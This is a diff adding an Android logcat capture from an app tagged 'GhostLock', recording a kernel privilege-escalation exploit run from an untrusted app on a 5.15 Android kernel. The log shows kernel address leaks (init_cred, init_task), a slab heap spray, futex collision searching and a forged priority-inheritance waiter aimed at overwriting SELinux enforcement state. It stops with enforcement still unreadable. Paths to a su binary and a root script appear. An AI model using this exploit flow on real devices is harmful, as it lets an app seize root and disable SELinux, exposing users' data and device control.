@@ -1,0 +1,1260 @@
+10-04 21:27:12.429  3198  3198 I GhostLock: PL| cpu pair: main=0 consumer=1
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] cpu pair: main=0 consumer=1
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| runtime home=/data/user_de/0/io.github.ghostlock.dace/files sock=/data/user_de/0/io.github.ghostlock.dace/files/glroot.sock su=/data/user_de/0/io.github.ghostlock.dace/files/su
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| runtime home=/data/user_de/0/io.github.ghostlock.dace/files script=/data/user_de/0/io.github.ghostlock.dace/files/.ghostlock_root.sh
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] churn metric = memfree-kB/s
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] waiting for <=2048 memfree-kB/s for 3 consecutive samples (min 3000ms, cap 60000ms, window 5000ms)
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] runtime home=/data/user_de/0/io.github.ghostlock.dace/files sock=/data/user_de/0/io.github.ghostlock.dace/files/glroot.sock su=/data/user_de/0/io.github.ghostlock.dace/files/su
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] runtime home=/data/user_de/0/io.github.ghostlock.dace/files script=/data/user_de/0/io.github.ghostlock.dace/files/.ghostlock_root.sh
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] churn metric = memfree-kB/s
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] waiting for <=2048 memfree-kB/s for 3 consecutive samples (min 3000ms, cap 60000ms, window 5000ms)
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] +5.0s memfree-kB/s=3049 calm<=2048 quiet=0/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] +5.0s memfree-kB/s=3049 calm<=2048 quiet=0/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] +10.0s memfree-kB/s=203 calm<=2048 quiet=1/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] +10.0s memfree-kB/s=203 calm<=2048 quiet=1/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] +15.0s memfree-kB/s=201 calm<=2048 quiet=2/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] +15.0s memfree-kB/s=201 calm<=2048 quiet=2/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [settle] +20.0s memfree-kB/s=50 calm<=2048 quiet=3/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [*] [settle] +20.0s memfree-kB/s=50 calm<=2048 quiet=3/3
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| current task leak failed; forged waiter keeps init_task
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| no external offsets match at /data/user_de/0/io.github.ghostlock.dace/files/offsets.json
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [+] [settle] firing: memfree-kB/s=50 (calm<=2048) after 20000ms, 4 samples
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.430  3198  3198 I GhostLock: PL| [-] current task leak failed; forged waiter keeps init_task
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] no external offsets match at /data/user_de/0/io.github.ghostlock.dace/files/offsets.json
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| soc: qcom/other; kernel_phys_load=0x40000000
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] soc: qcom/other; kernel_phys_load=0x40000000
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| iomem cache: no usable dump, keeping the built-in geometry
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] iomem cache: no usable dump, keeping the built-in geometry
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] startup context pid=3249 uid=10089 euid=10089 gid=10089 egid=10089 boot_ms=427407 attr=u:r:untrusted_app:s0:c89,c256,c512,c768 enforce=unreadable
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] startup limits pid=3249 NoNewPrivs=0 Seccomp=2 Seccomp_filters=1
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] build config pid=3249 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] p0 profile pid=3249 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] state pid=3249 ce=locked procs=2 memfree=161640 kB memavail=1018668 kB swapfree=1572860 kB zone_free=0 zone_managed=0 pcp_sum=0 pcp_max=0 batch=0 high=0 mm_struct=?0/0/0 alloc_pages_per_s=0
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [+] mm slab order=2 source=offsets entry slab=16384 bytes
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.431  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| owner pool: nothing leaked -- falling back to init_task
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| owner pool: 1 tasks
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL|   owner[0]=0xffffff8002bc26c0
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| main thread running on cpu=0
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [T+0ms] exploit start
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| SELinux enforce unreadable; assuming enforcing and running W1
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.432  3198  3198 I GhostLock: PL| [T+1ms] pre-W1 drain
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [-] owner pool: nothing leaked -- falling back to init_task
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| W1 payload: child-node (stores base+0x100)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| W1: SELinux attempt 1/3
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] owner pool: 1 tasks
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*]   owner[0]=0xffffff8002bc26c0
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] main thread running on cpu=0
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [T+0ms] exploit start
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [-] SELinux enforce unreadable; assuming enforcing and running W1
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [T+1ms] pre-W1 drain
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] W1 payload: child-node (stores base+0x100)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] W1: SELinux attempt 1/3
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [T+226ms]   heap spray start
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [T+226ms]   heap spray start
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +539ms
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [spray] mm spray + kernelsnitch ready (cpu=4) +539ms
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [spray] finding futex collisions... +1145ms
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [spray] finding futex collisions... +1145ms
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.433  3198  3198 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [spray] early collision screen 12/3 at 37%
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [spray]   still finding collisions (2s) 37% (futex 0x3000000/0x1000000000)...
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] [spray]   still finding collisions (2s) 37% (futex 0x3000000/0x1000000000)...
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [spray] futex collisions found +3303ms
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] [spray] futex collisions found +3303ms
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [spray] mm_struct leaked=0xffffff8046dd6800 +3334ms
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [spray] leaked=ffffff8046dd6800 slab_base=ffffff8046dd4000 frag_order=2
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| payload waiter@ffffff8046dd5180 compact=1 child=1 value=ffffff8046dd4100 target=ffffff8002d240f8
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL|   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL|   pi_tree    = {pc=ffffff8046dd4100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL|   store bytes: 00 41 dd (enforcing/checkreqprot/initialized)
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8046dd6800 +3334ms
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] [spray] leaked=ffffff8046dd6800 slab_base=ffffff8046dd4000 frag_order=2
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] payload waiter@ffffff8046dd5180 compact=1 child=1 value=ffffff8046dd4100 target=ffffff8002d240f8
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*]   pi_tree    = {pc=ffffff8046dd4100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*]   store bytes: 00 41 dd (enforcing/checkreqprot/initialized)
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [*] [churn] 4198 memfree-kB/s memfree=109584 kB memavail=939992 kB
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [churn] 4198 memfree-kB/s memfree=109584 kB memavail=939992 kB
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| mm slab probe unreadable errno=13
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.434  3198  3198 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| mm slab probe unreadable errno=13
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [spray] payload ready +3486ms
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] [spray] payload ready +3486ms
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] prepare_kernel_page ok attempt=1 +3684ms
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| prepare_kernel_page ok attempt=1 +3684ms
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] [T+3910ms]   heap spray done
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [T+3910ms]   heap spray done
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff8046dd4000 unverified
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff8046dd4000 unverified
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] owner thread tid=6053 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| owner thread tid=6053 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] waiter thread tid=6052 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| waiter thread tid=6052 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] waiter futex armed tid=6052 cpu=0 wait_sec=1
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| main requeue target waiter_tid=6052 self=3249 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| [*] main requeue target waiter_tid=6052 self=3249 cpu=0
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| waiter futex armed tid=6052 cpu=0 wait_sec=1
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce=-1 (waiting for the walk)
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.435  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.435  3198  3198 I GhostLock: PL|   [ckpt] t+0ms enforce=-1
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce=-1 (waiting for the walk)
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] t+0ms enforce=-1
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] waiter futex done tid=6052 cpu=0 ret=-1 errno=11 sigusr1=1
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| waiter futex done tid=6052 cpu=0 ret=-1 errno=11 sigusr1=1
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] mcast route enter walk#1 self=6052 cpu=0 waiter_tid=6052 page=ffffff8046dd4000 lock=ffffff8046dd4e80 task=ffffff8046dd5280 target=ffffff8002d240f8 value=ffffff8046dd4100 off=96 attempts=1 probe=0
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| mcast route enter walk#1 self=6052 cpu=0 waiter_tid=6052 page=ffffff8046dd4000 lock=ffffff8046dd4e80 task=ffffff8046dd5280 target=ffffff8002d240f8 value=ffffff8046dd4100 off=96 attempts=1 probe=0
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff8046dd4100 left=0000000000000000
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff8046dd4100 left=0000000000000000
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] mcast route seq=1 walk#1 lock=ffffff8046dd4e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=6052 cpu=0
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| mcast route seq=1 walk#1 lock=ffffff8046dd4e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=6052 cpu=0
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*] consumer thread tid=6054 cpu=1 (target=1)
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| consumer thread tid=6054 cpu=1 (target=1)
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.436  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] t+100ms enforce=-1
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] t+100ms enforce=-1
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.437  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] t+200ms enforce=-1
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] t+200ms enforce=-1
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| 
+10-04 21:27:12.438  3198  3198 I GhostLock: PL| [*]   [ckpt] post-requeue enforce unreadable
+10-04 21:27:12.438  3198  3198 I GhostLock: PL|   [ckpt] post-requeue enforce unreadable
